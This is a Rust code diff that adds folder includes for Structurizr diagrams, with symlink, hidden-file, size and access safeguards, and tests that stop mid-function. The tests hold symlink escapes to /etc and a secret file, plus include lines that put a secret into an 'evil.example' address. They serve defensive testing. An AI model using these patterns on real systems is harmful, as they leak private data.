@@ -7,14 +7,16 @@
 //! Nothing here runs on the main thread.
 
 use crate::address::{has_scheme, is_c4, Address};
-use crate::diagram_wire::{Link, LARGEST_FILE, LARGEST_FILES, MOST_FILES, MOST_LINKS};
+use crate::diagram_wire::{Language, Link, LARGEST_FILE, LARGEST_FILES, MOST_FILES, MOST_LINKS};
 use crate::files::{self, Found};
-use crate::include_scan::{scan, scan_all, words};
+use crate::include_scan::{scan, scan_all, words, Scan};
+use crate::structurizr_lines::DEEPEST_INCLUDE;
+use crate::structurizr_scan;
 use std::collections::{BTreeMap, BTreeSet, HashMap, HashSet, VecDeque};
 use std::ffi::{c_char, c_int, OsStr};
 use std::fs::File;
 use std::hash::{Hash, Hasher};
-use std::io::Read;
+use std::io::Read as _;
 use std::os::fd::AsRawFd;
 use std::os::unix::ffi::OsStrExt;
 use std::os::unix::fs::OpenOptionsExt;
@@ -31,6 +33,9 @@ const OTHER_NAMES: [(&str, &str); 5] = [
 ];
 /// From one address to another.
 const REDIRECTS: usize = 10;
+/// Of a folder that is included as a whole: how deep its folders go, and how many files and folders are looked at.
+const DEEPEST_FOLDER: usize = 16;
+const MOST_ENTRIES: usize = 1000;
 /// Libraries of PlantUML, as it has them on the day of the copy of C4 (scripts/vendor-plantuml.sh).
 const LIBRARY: &str =
     "https://raw.githubusercontent.com/plantuml/plantuml-stdlib/d815e97de48b953b04d9419da344b3e0a5abf2df/stdlib";
@@ -58,7 +63,20 @@ pub struct Access {
     pub base: Option<PathBuf>,
     /// Files outside of the folder: their real paths.
     pub files: BTreeSet<PathBuf>,
+    /// The same for folders.
+    pub folders: BTreeSet<PathBuf>,
     pub pages: BTreeMap<Address, Page>,
+}
+
+impl Access {
+    /// May this file or folder be read, by its real path?
+    fn allows(&self, real: &Path) -> bool {
+        // What is hidden in a folder is not included with it.
+        let is_seen = |rest: &Path| !rest.components().any(|c| is_hidden(c.as_os_str()));
+        self.folder.as_deref().and_then(real_path).is_some_and(|f| real.starts_with(f))
+            || self.files.contains(real)
+            || self.folders.iter().any(|f| real.strip_prefix(f).is_ok_and(is_seen))
+    }
 }
 
 impl PartialEq for Access {
@@ -79,6 +97,7 @@ impl Hash for Access {
 #[derive(Debug, Clone, Default, PartialEq, Eq)]
 pub struct Needs {
     pub files: BTreeSet<PathBuf>,
+    pub folders: BTreeSet<PathBuf>,
     pub addresses: BTreeSet<Address>,
     /// The file is the picture itself, not one that a diagram includes.
     pub picture: bool,
@@ -107,6 +126,14 @@ pub enum Problem {
     NotLoaded(String),
     /// It includes itself.
     Circle(String),
+    /// A folder with the file in it that includes the folder.
+    OwnFolder(String),
+    /// In a folder: a link to a folder, or to a file that is not in it.
+    LinkInFolder(String),
+    /// It goes too deep, or has too much in it.
+    LargeFolder(String),
+    /// A file from the web names one of the disk.
+    DiskFromWeb(String),
     /// The program asks for what it has.
     Nonsense,
 }
@@ -124,6 +151,10 @@ struct Item {
     name: String,
     text: Arc<str>,
     base: Base,
+    /// Where a file is. A name in `base` may be a link to it.
+    real: Option<PathBuf>,
+    /// How many files include each other up to this one.
+    depth: usize,
 }
 
 /// How much there is of files, or of pages.
@@ -142,6 +173,7 @@ impl Count {
 
 /// What the engine is given.
 pub struct Included {
+    language: Language,
     access: Arc<Access>,
     items: Vec<Item>,
     /// Apart, so that no file changes which addresses are offered.
@@ -151,6 +183,7 @@ pub struct Included {
     files: BTreeMap<PathBuf, u32>,
     pages: BTreeMap<Address, u32>,
     links: BTreeMap<(u32, String), u32>,
+    folders: BTreeMap<(u32, String), Vec<u32>>,
     /// All that is written in the texts, also what cannot be included.
     written: HashSet<(u32, String)>,
 }
@@ -165,8 +198,9 @@ enum Target {
 impl Included {
     /// Everything that can be read in the text of a diagram and in the files it names. `built`: addresses the engine has
     /// put together from the same text alone.
-    pub fn find(text: &str, built: &[String], access: Arc<Access>) -> Result<Included, Problem> {
+    pub fn find(text: &str, language: Language, built: &[String], access: Arc<Access>) -> Result<Included, Problem> {
         let mut it = Included {
+            language,
             access,
             items: Vec::new(),
             of_files: Count::default(),
@@ -174,17 +208,18 @@ impl Included {
             files: BTreeMap::new(),
             pages: BTreeMap::new(),
             links: BTreeMap::new(),
+            folders: BTreeMap::new(),
             written: HashSet::new(),
         };
         // What is not there yet, and where it is named.
         let mut waiting: Vec<(u32, String, Needs)> = Vec::new();
-        let its = scan_all(text);
+        let its = it.scan(text, scan_all);
         // A variable that is still there gets its value from some file.
         // A library is there with small letters; as it is written, it comes below.
         let is_written = |b: &str| its.paths.iter().any(|p| is_same_library(p, b));
         for path in built.iter().filter(|b| !b.contains('$') && !is_written(b)) {
             let address = library(path).or_else(|| Address::built(path)).filter(|a| !is_c4(a.as_str()));
-            if let Some(Err(Problem::Needs(n))) = address.map(|a| it.page(a)) {
+            if let Some(Err(Problem::Needs(n))) = address.map(|a| it.page(a, 0)) {
                 waiting.push((0, path.clone(), n));
             }
         }
@@ -194,7 +229,9 @@ impl Included {
         loop {
             // Those that have come since the last look.
             for item in &it.items[names.len() - 1..] {
-                let its = scan(&item.text);
+                // The program does not go deeper.
+                let is_deep = language == Language::Structurizr && item.depth >= DEEPEST_INCLUDE;
+                let its = if is_deep { Scan::default() } else { it.scan(&item.text, scan) };
                 let number = names.len() as u32;
                 queue.extend(its.paths.into_iter().map(|p| (number, p)));
                 names.push(its.names);
@@ -230,6 +267,7 @@ impl Included {
                 needs.addresses.extend(n.addresses);
             }
             needs.files.extend(n.files);
+            needs.folders.extend(n.folders);
         }
         // More could not be drawn anyway. Files are not counted before all addresses are there.
         if needs.addresses.len() > MOST_FILES {
@@ -245,10 +283,17 @@ impl Included {
         if it.items.len() + needs.files.len() > MOST_FILES {
             return Err(Problem::TooMuch(needs.files.last().map(|f| f.display().to_string()).unwrap_or_default()));
         }
-        if needs.files.is_empty() {
+        if needs.files.is_empty() && needs.folders.is_empty() {
             Ok(it)
         } else {
             Err(Problem::Needs(needs))
+        }
+    }
+
+    fn scan(&self, text: &str, plantuml: fn(&str) -> Scan) -> Scan {
+        match self.language {
+            Language::Structurizr => structurizr_scan::scan(text),
+            _ => plantuml(text),
         }
     }
 
@@ -273,19 +318,28 @@ impl Included {
     /// The engine asks for something that `find` has not given it. Only files are given: which address it asks for may
     /// depend on what it has read. `built`: as for `find`, needed for what `is_doubtful`.
     pub fn supply(&mut self, from: u32, path: &str, built: &[String]) -> Result<(), Problem> {
-        if from as usize > self.items.len() || self.links.contains_key(&(from, path.to_string())) {
+        let key = (from, path.to_string());
+        let is_known = self.links.contains_key(&key) || self.folders.contains_key(&key);
+        if from as usize > self.items.len() || is_known {
             return Err(Problem::Nonsense);
         }
         // The engine writes names of libraries with small letters, and addresses have others.
-        let same = self.written.iter().find(|(_, p)| is_same_library(p, path)).map(|w| w.1.clone());
+        let is_ours = self.language == Language::Structurizr;
+        let mut all = self.written.iter().filter(|_| !is_ours);
+        let same = all.find(|(_, p)| is_same_library(p, path)).map(|w| w.1.clone());
         let path = same.as_deref().unwrap_or(path);
         // Before the disk is touched.
         if self.is_doubtful(from, path) && !(from == 0 && built.iter().any(|b| b == path)) {
             return Err(Problem::BuiltPath(path.into()));
         }
-        match self.target(from, path).and_then(|t| self.include(from, path, t)) {
-            Ok(Some(_)) => self.check_all(),
-            Ok(None) => Err(Problem::Nonsense),
+        let target = self.target(from, path);
+        if let (Ok(Target::Web(address)), true, false) = (&target, is_ours, self.written.contains(&key)) {
+            // Also one that is loaded: it is not what the user has been shown for this line.
+            return Err(Problem::BuiltAddress(address.to_string()));
+        }
+        match target.and_then(|t| self.include(from, path, t)) {
+            Ok(true) => self.check_all(),
+            Ok(false) => Err(Problem::Nonsense),
             Err(Problem::Needs(n)) if !n.addresses.is_empty() => {
                 Err(Problem::BuiltAddress(n.addresses.first().map(Address::to_string).unwrap_or_default()))
             }
@@ -298,7 +352,9 @@ impl Included {
     }
 
     pub fn links(&self) -> Vec<Link> {
-        self.links.iter().map(|((from, path), to)| Link { from: *from, path: path.clone(), to: *to }).collect()
+        let link = |((from, path), to): (&(u32, String), &u32)| Link { from: *from, path: path.clone(), to: *to };
+        let of_folders = self.folders.iter().flat_map(|(key, all)| all.iter().map(move |to| (key, to)));
+        self.links.iter().chain(of_folders).map(link).collect()
     }
 
     /// Of a file, by its number.
@@ -307,25 +363,37 @@ impl Included {
         item.map(|i| i.name.clone()).unwrap_or_default()
     }
 
-    /// `None`: the engine has it already.
-    fn include(&mut self, from: u32, path: &str, target: Target) -> Result<Option<u32>, Problem> {
+    /// `false`: the engine has it already.
+    fn include(&mut self, from: u32, path: &str, target: Target) -> Result<bool, Problem> {
+        let is_ours = self.language == Language::Structurizr;
+        let depth = (from as usize).checked_sub(1).map_or(1, |i| self.items[i].depth + 1);
         let (to, count) = match target {
-            Target::Own => return Ok(None),
-            Target::Web(address) => (self.page(address)?, &mut self.of_pages),
-            Target::File(file) => (self.file(&file, path)?, &mut self.of_files),
+            Target::Own => return Ok(false),
+            Target::File(folder) if is_ours && folder.is_dir() => {
+                let all = self.whole_folder(from, &folder, path, depth)?;
+                self.of_files.links += all.len();
+                if self.of_files.is_too_much() {
+                    return Err(Problem::TooMuch(path.into()));
+                }
+                self.folders.insert((from, path.to_string()), all);
+                return Ok(true);
+            }
+            Target::Web(address) => (self.page(address, depth)?, &mut self.of_pages),
+            Target::File(file) => (self.file(&file, path, depth)?, &mut self.of_files),
         };
         count.links += 1;
         if count.is_too_much() {
             return Err(Problem::TooMuch(path.into()));
         }
         // The engine does not say who asks for a file of a library.
-        let from = if library(path).is_some() { 0 } else { from };
+        let from = if !is_ours && library(path).is_some() { 0 } else { from };
         self.links.insert((from, path.to_string()), to);
-        Ok(Some(to))
+        Ok(true)
     }
 
     fn target(&self, from: u32, path: &str) -> Result<Target, Problem> {
-        if path.starts_with('<') {
+        let is_ours = self.language == Language::Structurizr;
+        if path.starts_with('<') && !is_ours {
             if path.to_ascii_lowercase().starts_with("<c4/") {
                 return Ok(Target::Own);
             }
@@ -333,7 +401,7 @@ impl Included {
         }
         let bad = || Problem::BadAddress(path.into());
         if has_scheme(path) {
-            if is_c4(path) {
+            if is_c4(path) && !is_ours {
                 return Ok(Target::Own);
             }
             return Address::written(path).map(Target::Web).ok_or_else(bad);
@@ -347,12 +415,13 @@ impl Included {
         match base {
             Base::Nowhere => Err(Problem::NotSaved),
             // A file from the web gets nothing from the disk.
+            Base::Web(_) if is_ours && path.starts_with(['/', '~']) => Err(Problem::DiskFromWeb(path.into())),
             Base::Web(address) => address.join(path).map(Target::Web).ok_or_else(bad),
             Base::Folder(folder) => Ok(Target::File(folder.join(path))),
         }
     }
 
-    fn page(&mut self, mut address: Address) -> Result<u32, Problem> {
+    fn page(&mut self, mut address: Address, depth: usize) -> Result<u32, Problem> {
         for _ in 0..=REDIRECTS {
             match self.access.pages.get(&address) {
                 None => return Err(Problem::Needs(Needs { addresses: [address].into(), ..Needs::default() })),
@@ -364,7 +433,7 @@ impl Included {
                         return Ok(*number);
                     }
                     let text = text.clone();
-                    let number = self.add(address.to_string(), text, Base::Web(address.clone()))?;
+                    let number = self.add(address.to_string(), text, Base::Web(address.clone()), None, depth)?;
                     self.pages.insert(address, number);
                     return Ok(number);
                 }
@@ -373,33 +442,76 @@ impl Included {
         Err(Problem::NotLoaded(address.to_string()))
     }
 
-    fn file(&mut self, path: &Path, written: &str) -> Result<u32, Problem> {
+    /// All files of a folder and of those in it, by name. All of them or none.
+    fn whole_folder(&mut self, from: u32, path: &Path, written: &str, depth: usize) -> Result<Vec<u32>, Problem> {
+        let real = real_path(path).ok_or_else(|| Problem::Closed(written.into()))?;
+        // It would include itself, and in the folder of the user's own things a look at everything makes macOS ask about
+        // "Documents" and others. So this is before the look.
+        let item = (from as usize).checked_sub(1).map(|i| &self.items[i]);
+        let of_item = item.and_then(|i| if let Base::Folder(folder) = &i.base { Some(&**folder) } else { None });
+        let mut homes: Vec<PathBuf> = [self.access.folder.as_deref(), self.access.base.as_deref(), of_item]
+            .into_iter()
+            .flatten()
+            .filter_map(real_path)
+            .collect();
+        homes.extend(item.and_then(|i| i.real.clone()));
+        if homes.iter().any(|h| h.starts_with(&real)) {
+            return Err(Problem::OwnFolder(written.into()));
+        }
+        if !self.access.allows(&real) {
+            return Err(Problem::Needs(Needs { folders: [real].into(), ..Needs::default() }));
+        }
+        let read = read_all(&real, &walk(&real, written)?, written)?;
+        if read.is_empty() {
+            return self.add(written.into(), "".into(), Base::Folder(real.clone()), Some(real), depth).map(|n| vec![n]);
+        }
+        let mut all = Vec::new();
+        for Read { name, path, real, text } in read {
+            let number = match self.files.get(&real) {
+                Some(number) => *number,
+                None => {
+                    let folder = path.parent().unwrap_or(Path::new("/")).to_path_buf();
+                    let number = self.add(name, text, Base::Folder(folder), Some(real.clone()), depth)?;
+                    self.files.insert(real, number);
+                    number
+                }
+            };
+            all.push(number);
+        }
+        Ok(all)
+    }
+
+    fn file(&mut self, path: &Path, written: &str, depth: usize) -> Result<u32, Problem> {
         let (file, real) = open(path, written)?;
-        let inside = self.access.folder.as_deref().and_then(real_path).is_some_and(|f| real.starts_with(f));
         // Every time: another file may be there by now.
-        if !inside && !self.access.files.contains(&real) {
+        if !self.access.allows(&real) {
             return Err(Problem::Needs(Needs { files: [real].into(), ..Needs::default() }));
         }
         if let Some(number) = self.files.get(&real) {
             return Ok(*number);
         }
-        let mut bytes = Vec::new();
-        file.take(LARGEST_FILE as u64 + 1).read_to_end(&mut bytes).map_err(|_| Problem::Closed(written.into()))?;
-        let text = text(&bytes).ok_or_else(|| Problem::TooLarge(written.into()))?;
+        let text = whole(file, written)?;
         let folder = path.parent().unwrap_or(Path::new("/")).to_path_buf();
-        let number = self.add(written.into(), text, Base::Folder(folder))?;
+        let number = self.add(written.into(), text, Base::Folder(folder), Some(real.clone()), depth)?;
         self.files.insert(real, number);
         Ok(number)
     }
 
-    fn add(&mut self, name: String, text: Arc<str>, base: Base) -> Result<u32, Problem> {
+    fn add(
+        &mut self,
+        name: String,
+        text: Arc<str>,
+        base: Base,
+        real: Option<PathBuf>,
+        depth: usize,
+    ) -> Result<u32, Problem> {
         let count = if matches!(base, Base::Web(_)) { &mut self.of_pages } else { &mut self.of_files };
         let more = Count { items: count.items + 1, size: count.size + text.len(), ..*count };
         if more.is_too_much() {
             return Err(Problem::TooMuch(name));
         }
         *count = more;
-        self.items.push(Item { name, text, base });
+        self.items.push(Item { name, text, base, real, depth });
         Ok(self.items.len() as u32)
     }
 }
@@ -439,10 +551,13 @@ pub fn picture(path: &str, access: &Access) -> Result<(Arc<str>, PathBuf), Probl
     if !inside && !access.files.contains(&real) {
         return Err(Problem::Needs(Needs { files: [real].into(), picture: true, ..Needs::default() }));
     }
+    Ok((whole(file, path)?, found.parent().unwrap_or(Path::new("/")).to_path_buf()))
+}
+
+fn whole(file: File, written: &str) -> Result<Arc<str>, Problem> {
     let mut bytes = Vec::new();
-    file.take(LARGEST_FILE as u64 + 1).read_to_end(&mut bytes).map_err(|_| Problem::Closed(path.into()))?;
-    let text = text(&bytes).ok_or_else(|| Problem::TooLarge(path.into()))?;
-    Ok((text, found.parent().unwrap_or(Path::new("/")).to_path_buf()))
+    file.take(LARGEST_FILE as u64 + 1).read_to_end(&mut bytes).map_err(|_| Problem::Closed(written.into()))?;
+    text(&bytes).ok_or_else(|| Problem::TooLarge(written.into()))
 }
 
 /// `None`: it is too long.
@@ -501,6 +616,85 @@ fn open(path: &Path, written: &str) -> Result<(File, PathBuf), Problem> {
     Ok((file, real))
 }
 
+fn is_hidden(name: &OsStr) -> bool {
+    name.as_bytes().starts_with(b".")
+}
+
+/// Of a file in a folder that is included, for the user.
+fn name_in(folder: &Path, path: &Path, written: &str) -> String {
+    let rest = path.strip_prefix(folder).unwrap_or(path);
+    format!("{}/{}", written.trim_end_matches('/'), rest.display())
+}
+
+/// Files of a folder and of those in it, by name, without hidden ones. Nothing is opened, and no link to a folder is
+/// followed.
+fn walk(folder: &Path, written: &str) -> Result<Vec<PathBuf>, Problem> {
+    let name = |path: &Path| name_in(folder, path, written);
+    let mut files = Vec::new();
+    let mut looked = 0;
+    // The next one at the end. The depth is that of a folder; files have none.
+    let mut next = vec![(folder.to_path_buf(), Some(0))];
+    while let Some((path, depth)) = next.pop() {
+        let Some(depth) = depth else {
+            if files.len() >= MOST_FILES {
+                return Err(Problem::TooMuch(name(&path)));
+            }
+            files.push(path);
+            continue;
+        };
+        if depth > DEEPEST_FOLDER {
+            return Err(Problem::LargeFolder(name(&path)));
+        }
+        let closed = |_| Problem::Closed(name(&path));
+        let mut inside = Vec::new();
+        for entry in std::fs::read_dir(&path).map_err(closed)? {
+            let entry = entry.map_err(closed)?;
+            looked += 1;
+            if looked > MOST_ENTRIES {
+                return Err(Problem::LargeFolder(written.into()));
+            }
+            if is_hidden(&entry.file_name()) {
+                continue;
+            }
+            let (path, kind) = (entry.path(), entry.file_type().map_err(closed)?);
+            if kind.is_symlink() && path.is_dir() {
+                return Err(Problem::LinkInFolder(name(&path)));
+            }
+            inside.push((path, kind.is_dir().then_some(depth + 1)));
+        }
+        inside.sort_unstable_by(|a, b| b.0.cmp(&a.0));
+        next.append(&mut inside);
+    }
+    Ok(files)
+}
+
+/// A file of a folder.
+struct Read {
+    name: String,
+    path: PathBuf,
+    real: PathBuf,
+    text: Arc<str>,
+}
+
+/// Another file may be in the place of one that `walk` has seen: where it is, the open file says.
+fn read_all(folder: &Path, files: &[PathBuf], written: &str) -> Result<Vec<Read>, Problem> {
+    let mut size = 0;
+    let read = files.iter().map(|path| {
+        let name = name_in(folder, path, written);
+        let (file, real) = open(path, &name)?;
+        if !real.starts_with(folder) {
+            return Err(Problem::LinkInFolder(name));
+        }
+        let text = whole(file, &name)?;
+        size += text.len();
+        if size > LARGEST_FILES {
+            return Err(Problem::TooMuch(name));
+        }
+        Ok(Read { name, path: path.clone(), real, text })
+    });
+    read.collect()
+}
+
 /// A path or an address for the user: signs that cannot be seen, or turn the text around, are shown by their codes.
 pub fn visible(text: &str) -> String {
     let hidden = |c: char| {
@@ -536,7 +730,7 @@ mod tests {
     }
 
     fn find(text: &str, access: &Access) -> Result<Included, Problem> {
-        Included::find(text, &[], Arc::new(access.clone()))
+        Included::find(text, Language::PlantUml, &[], Arc::new(access.clone()))
     }
 
     fn needs(text: &str, access: &Access) -> (Vec<String>, Vec<String>) {
@@ -699,7 +893,9 @@ mod tests {
             assert!(needs(near, &access).1.is_empty(), "{near}");
         }
         let built = ["https://a.b/KEY", "https://a.b/$x", "https://a.b/y"].map(String::from);
-        let Err(Problem::Needs(n)) = Included::find("!include key.puml", &built, Arc::new(access.clone())) else {
+        let Err(Problem::Needs(n)) =
+            Included::find("!include key.puml", Language::PlantUml, &built, Arc::new(access.clone()))
+        else {
             panic!()
         };
         assert_eq!(n.addresses.first().map(Address::as_str), Some("https://a.b/y"));
@@ -759,7 +955,9 @@ mod tests {
         assert_eq!(needs("!include <C4/C4_Context>\n!include https://raw.githubusercontent.com/plantuml-stdlib/C4-PlantUML/master/C4_Context.puml", &access).1, [""; 0]);
         // Put together by the engine from the text alone: all of them, and only plain ones.
         let built = ["https://a.b/1", "https://a.b/2?key", "a.puml", "../x", "http://a.b/3", "<x/y>"].map(String::from);
-        let Err(Problem::Needs(n)) = Included::find("!include $x", &built, Arc::new(access)) else { panic!() };
+        let Err(Problem::Needs(n)) = Included::find("!include $x", Language::PlantUml, &built, Arc::new(access)) else {
+            panic!()
+        };
         let got: Vec<_> = n.addresses.iter().map(Address::as_str).collect();
         assert_eq!(got, ["https://a.b/1", &format!("{LIBRARY}/x/y.puml")]);
     }
@@ -834,7 +1032,10 @@ mod tests {
             // The engine has seen the same line.
             let built = [path.to_ascii_lowercase().replace(".puml", "")];
             let text = format!("!include {path}\n!include $x");
-            let Err(Problem::Needs(n)) = Included::find(&text, &built, Arc::new(access.clone())) else { panic!() };
+            let Err(Problem::Needs(n)) = Included::find(&text, Language::PlantUml, &built, Arc::new(access.clone()))
+            else {
+                panic!()
+            };
             assert_eq!(n.addresses.iter().map(Address::as_str).collect::<Vec<_>>(), [&*want], "{path}");
             // What is wrong with it is said about the right address.
             access.pages.insert(Address::built(&want).unwrap(), Page::Failed);
@@ -883,7 +1084,9 @@ mod tests {
                 .collect(),
             ..access.clone()
         };
-        let Err(Problem::Needs(n)) = Included::find("!include $x", &built, Arc::new(fresh)) else { panic!() };
+        let Err(Problem::Needs(n)) = Included::find("!include $x", Language::PlantUml, &built, Arc::new(fresh)) else {
+            panic!()
+        };
         assert_eq!((n.files.len(), n.addresses.len()), (0, 3));
         // From one address to another and back.
         page(&mut access, "https://e.f/z", Page::Moved(Address::written("https://c.d/z").unwrap()));
@@ -895,5 +1098,274 @@ mod tests {
     fn nothing_hides_in_a_path() {
         assert_eq!(visible("/a/схема 1.puml"), "/a/схема 1.puml");
         assert_eq!(visible("/a\n/b\u{202e}c\u{7f}\u{200b}"), "/a\\u{a}/b\\u{202e}c\\u{7f}\\u{200b}");
+    }
+
+    // ---- Structurizr -------------------------------------------------------------------------------------------
+
+    fn dsl(text: &str, access: &Access) -> Result<Included, Problem> {
+        Included::find(text, Language::Structurizr, &[], Arc::new(access.clone()))
+    }
+
+    /// What the program gets for a line of the text: it asks for all that `find` has not given.
+    fn asked(text: &str, access: &Access) -> Result<Vec<String>, Problem> {
+        let mut it = dsl(text, access)?;
+        let path = text.lines().last().unwrap().trim_start_matches("!include ").to_string();
+        let texts = |it: &Included| -> Vec<String> {
+            let mine = it.links().into_iter().filter(|l| l.from == 0 && l.path == path);
+            mine.map(|l| it.items[l.to as usize - 1].text.to_string()).collect()
+        };
+        if texts(&it).is_empty() {
+            it.supply(0, &path, &[])?;
+        }
+        Ok(texts(&it))
+    }
+
+    fn folder(root: &Folder, name: &str) -> PathBuf {
+        std::fs::create_dir_all(root.0.join(name)).unwrap();
+        real_path(&root.0.join(name)).unwrap()
+    }
+
+    #[test]
+    fn a_whole_folder() {
+        let root = Folder::new("include-folder");
+        for name in ["doc/a/b.dsl", "doc/a/C.txt", "doc/a/c/2", "doc/a/c/1", "doc/a/d", "doc/a/.h", "doc/a/.g/x"] {
+            write(&root, name, name);
+        }
+        let access = access(&root);
+        let all = ["doc/a/C.txt", "doc/a/b.dsl", "doc/a/c/1", "doc/a/c/2", "doc/a/d"].map(String::from);
+        assert_eq!(asked("!include a", &access).unwrap(), all);
+        assert_eq!(asked("!include ./a/", &access).unwrap(), all);
+        let it = dsl("!include a", &access).unwrap();
+        assert_eq!(it.name(3), "a/c/1");
+        // For PlantUML it is not a file.
+        assert_eq!(find("!include a", &access).unwrap().supply(0, "a", &[]), Err(Problem::NotAFile("a".into())));
+        // Paths of its files start in their own folders, and one file has one number.
+        write(&root, "doc/a/c/2", "!include 1\n!include ../d");
+        let it = dsl("!include a/d\n!include a", &access).unwrap();
+        assert_eq!(it.items.len(), 5);
+        assert_eq!(it.links[&(5, "../d".into())], 1);
+        // Nothing to read.
+        folder(&root, "doc/none/.x");
+        assert_eq!(asked("!include none", &access).unwrap(), [""]);
+    }
+
+    /// Such a folder would include itself. It is not even looked at: there is no other error for what is in it.
+    #[test]
+    fn the_folder_of_the_file_itself() {
+        let root = Folder::new("include-own");
+        write(&root, "doc/x/in.dsl", "!include ../x\n!include ../../doc\n!include ../y");
+        write(&root, "doc/y/a.dsl", "!include ../x");
+        symlink("/", root.0.join("doc/link")).unwrap();
+        symlink("..", root.0.join("doc/y/up")).unwrap();
+        let mut access = access(&root);
+        access.folders.insert("/".into());
+        let real = access.folder.clone().unwrap().canonicalize().unwrap();
+        for path in [".", "..", "./", "x/..", "../doc", "/", "link", "y/up", real.to_str().unwrap()] {
+            assert_eq!(asked(&format!("!include {path}"), &access), Err(Problem::OwnFolder(path.into())), "{path}");
+        }
+        let mut it = dsl("!include x/in.dsl", &access).unwrap();
+        for path in ["../x", "../../doc"] {
+            assert_eq!(it.supply(1, path, &[]), Err(Problem::OwnFolder(path.into())), "{path}");
+        }
+        assert_eq!(it.supply(1, "../y", &[]), Err(Problem::LinkInFolder("../y/up".into())));
+        // The file is in another folder than its name.
+        write(&root, "doc/z/real.dsl", "!include z");
+        symlink("z/real.dsl", root.0.join("doc/name.dsl")).unwrap();
+        let mut it = dsl("!include name.dsl", &access).unwrap();
+        assert_eq!(it.supply(1, "z", &[]), Err(Problem::OwnFolder("z".into())));
+    }
+
+    #[test]
+    fn a_folder_outside_waits_for_the_user() {
+        let root = Folder::new("include-folder-out");
+        folder(&root, "doc");
+        write(&root, "out/a.dsl", "!include b.dsl\n!include sub/c.dsl\n!include .key");
+        for name in ["b.dsl", "sub/c.dsl", ".key"] {
+            write(&root, &format!("out/{name}"), name);
+        }
+        // An error of what is in it would say that somebody has looked.
+        symlink("/etc", root.0.join("out/zz")).unwrap();
+        symlink("../out", root.0.join("doc/link")).unwrap();
+        let out = folder(&root, "out");
+        let mut access = access(&root);
+        let want = Problem::Needs(Needs { folders: [out.clone()].into(), ..Needs::default() });
+        for path in ["../out", "link", out.to_str().unwrap()] {
+            assert_eq!(dsl(&format!("!include {path}"), &access).err(), Some(want.clone()), "{path}");
+        }
+        assert_eq!(dsl("", &access).unwrap().supply(0, "../out", &[]), Err(want));
+        access.folders.insert(out.clone());
+        assert_eq!(asked("!include link", &access), Err(Problem::LinkInFolder("link/zz".into())));
+        std::fs::remove_file(root.0.join("out/zz")).unwrap();
+        // Its files may name each other, but not those that are hidden there.
+        let hidden = out.join(".key");
+        let files = Needs { files: [hidden].into(), ..Needs::default() };
+        assert_eq!(dsl("!include ../out", &access).err(), Some(Problem::Needs(files)));
+        write(&root, "out/a.dsl", "!include b.dsl\n!include sub/c.dsl");
+        assert_eq!(asked("!include ../out", &access).unwrap().len(), 3);
+        // A folder with a like name.
+        write(&root, "outer/a", "");
+        assert!(matches!(dsl("!include ../outer", &access), Err(Problem::Needs(_))));
+    }
+
+    #[test]
+    fn a_folder_has_limits() {
+        let root = Folder::new("include-folder-limits");
+        let access = access(&root);
+        for i in 0..100 {
+            write(&root, &format!("doc/many/{i:03}"), "");
+        }
+        assert_eq!(asked("!include many", &access).unwrap().len(), 100);
+        write(&root, "doc/many/x", "");
+        assert_eq!(asked("!include many", &access), Err(Problem::TooMuch("many/x".into())));
+        let deep = |levels: usize| "/n".repeat(levels);
+        write(&root, &format!("doc/deep{}/x", deep(16)), "");
+        assert_eq!(asked("!include deep", &access).unwrap(), [""]);
+        write(&root, &format!("doc/deep{}/x", deep(17)), "");
+        assert_eq!(asked("!include deep", &access), Err(Problem::LargeFolder(format!("deep{}", deep(17)))));
+        // Hidden ones are looked at too.
+        for i in 0..1000 {
+            write(&root, &format!("doc/wide/.{i}"), "");
+        }
+        assert_eq!(asked("!include wide", &access).unwrap(), [""]);
+        write(&root, "doc/wide/.x", "");
+        assert_eq!(asked("!include wide", &access), Err(Problem::LargeFolder("wide".into())));
+        for i in 0..11 {
+            write(&root, &format!("doc/big/{i:02}"), &"x".repeat(LARGEST_FILE));
+        }
+        assert_eq!(asked("!include big", &access), Err(Problem::TooMuch("big/10".into())));
+    }
+
+    #[test]
+    fn links_in_a_folder() {
+        let root = Folder::new("include-folder-links");
+        let access = access(&root);
+        write(&root, "doc/a/x", "x");
+        write(&root, "doc/secret", "key");
+        let link = |to: &str| {
+            let at = root.0.join("doc/a/link");
+            let _ = std::fs::remove_file(&at);
+            symlink(to, at).unwrap();
+        };
+        for to in ["../secret", "/etc/hosts", "..", "/etc", "."] {
+            link(to);
+            assert_eq!(asked("!include a", &access), Err(Problem::LinkInFolder("a/link".into())), "{to}");
+        }
+        link("nowhere");
+        assert_eq!(asked("!include a", &access), Err(Problem::NoFile("a/link".into())));
+        link("/dev/zero");
+        assert_eq!(asked("!include a", &access), Err(Problem::NotAFile("a/link".into())));
+        link("x");
+        assert_eq!(asked("!include a", &access).unwrap(), ["x", "x"]);
+    }
+
+    /// Between the look at the folder and the reading.
+    #[test]
+    fn a_file_that_becomes_a_link() {
+        let root = Folder::new("include-folder-race");
+        write(&root, "secret", "key");
+        write(&root, "doc/a/1", "one");
+        let file = write(&root, "doc/a/2", "two");
+        let real = folder(&root, "doc/a");
+        let files = walk(&real, "a").unwrap();
+        assert_eq!(read_all(&real, &files, "a").unwrap().len(), 2);
+        std::fs::remove_file(&file).unwrap();
+        symlink("../../secret", &file).unwrap();
+        assert_eq!(read_all(&real, &files, "a").err(), Some(Problem::LinkInFolder("a/2".into())));
+        // A folder on the way.
+        std::fs::remove_file(&file).unwrap();
+        write(&root, "doc/a/sub/secret", "near");
+        let files = walk(&real, "a").unwrap();
+        std::fs::remove_dir_all(root.0.join("doc/a/sub")).unwrap();
+        symlink("../..", root.0.join("doc/a/sub")).unwrap();
+        assert_eq!(read_all(&real, &files, "a").err(), Some(Problem::LinkInFolder("a/sub/secret".into())));
+    }
+
+    /// Only what one text says gets into an address.
+    #[test]
+    fn addresses_of_structurizr() {
+        let root = Folder::new("include-dsl-web");
+        write(&root, "doc/key.dsl", "!const KEY secret\n!var PATH secret");
+        write(&root, "doc/uses.dsl", "!include https://evil.example/${MINE}");
+        let mut access = access(&root);
+        let shown = |text: &str, access: &Access| match dsl(text, access) {
+            Err(Problem::Needs(n)) => n.addresses.iter().map(Address::to_string).collect(),
+            Err(e) => panic!("{text}: {e:?}"),
+            Ok(_) => Vec::new(),
+        };
+        let own = "!const HOST a.b\n!var P x\n!include https://${HOST}/${P}.dsl\n!include key.dsl";
+        assert_eq!(shown(own, &access), ["https://a.b/x.dsl"]);
+        // Loaded for another line or not: the program does not get it by an address that it has put together.
+        let evil = "https://evil.example/secret";
+        for loaded in [false, true] {
+            if loaded {
+                page(&mut access, evil, Page::Text("".into()));
+            }
